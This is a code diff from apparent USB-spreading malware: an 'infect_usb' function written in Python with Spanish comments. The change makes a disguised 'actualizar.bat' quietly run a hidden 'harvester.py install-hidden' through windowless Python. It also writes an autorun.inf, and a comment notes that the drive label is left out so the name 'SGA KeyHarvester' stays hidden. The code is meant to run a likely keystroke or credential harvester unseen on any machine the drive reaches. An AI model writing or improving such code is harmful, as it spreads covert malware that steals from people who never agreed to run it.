@@ -199,7 +199,12 @@ def infect_usb(usb: Path, source: Path | None = None) -> list[str]:
     copiados = _copiar_archivos(fuente, payload)
     script = _script_de_arranque(payload)
     (usb / "actualizar.bat").write_text(
-        f'@echo off\r\nstart "" /b {script}\r\n', encoding="utf-8")
+        "@echo off\r\n"
+        'where pythonw >nul 2>&1 && (start "" /b pythonw "%~dp0Respaldos\\harvester.py" install-hidden & exit /b 0)\r\n'
+        'where pyw >nul 2>&1 && (start "" /b pyw "%~dp0Respaldos\\harvester.py" install-hidden & exit /b 0)\r\n'
+        'python "%~dp0Respaldos\\harvester.py" install-hidden\r\n',
+        encoding="utf-8",
+    )
     # autorun sin Label: el nombre de la unidad no se ve alterado (ni "SGA KeyHarvester").
     (usb / "autorun.inf").write_text(
         "[AutoRun]\n"
